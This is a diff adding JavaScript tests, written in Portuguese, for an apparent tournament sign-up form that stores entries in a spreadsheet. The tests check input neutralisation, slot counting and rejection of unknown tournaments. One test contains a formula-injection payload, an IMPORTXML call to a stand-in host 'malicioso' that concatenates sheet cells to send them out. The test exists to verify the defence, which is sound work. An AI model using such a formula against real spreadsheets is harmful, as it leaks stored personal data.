@@ -132,3 +132,28 @@ test('campos inválidos são recusados mesmo se o navegador deixar passar', () =
     assert.strictEqual(sheet._dados.length, 0, rotulo + ' não pode gravar');
   }
 });
+
+test('nome com fórmula não vira fórmula ativa na planilha', () => {
+  const sheet = planilhaFalsa();
+  const ataque = '=IMPORTXML("https://malicioso/?d="&CONCATENATE(A1:J99),"//a")';
+  assert.strictEqual(post(carregar(sheet), valido({ nome: ataque })).ok, true);
+  const gravado = sheet._dados[0][1];
+  assert.ok(gravado.startsWith("'"), `gravado como fórmula ativa: ${gravado}`);
+  assert.ok(gravado.includes('IMPORTXML'), 'o nome não pode sumir, só ser neutralizado');
+});
+
+test('não dá para esgotar as vagas repetindo o mesmo torneio numa inscrição', () => {
+  const sheet = planilhaFalsa();
+  const api = carregar(sheet);
+  // contar() soma cada ocorrência da célula "Torneios": 50 repetições = 50 vagas
+  post(api, valido({ torneios: Array(50).fill('pokemon-standard') }));
+  assert.ok((api.contar(sheet)['pokemon-standard'] || 0) <= 1,
+    'uma inscrição não pode ocupar mais de uma vaga');
+});
+
+test('torneio inventado é recusado', () => {
+  const sheet = planilhaFalsa();
+  const r = post(carregar(sheet), valido({ torneios: ['nao-existe'] }));
+  assert.strictEqual(r.ok, false);
+  assert.strictEqual(sheet._dados.length, 0);
+});
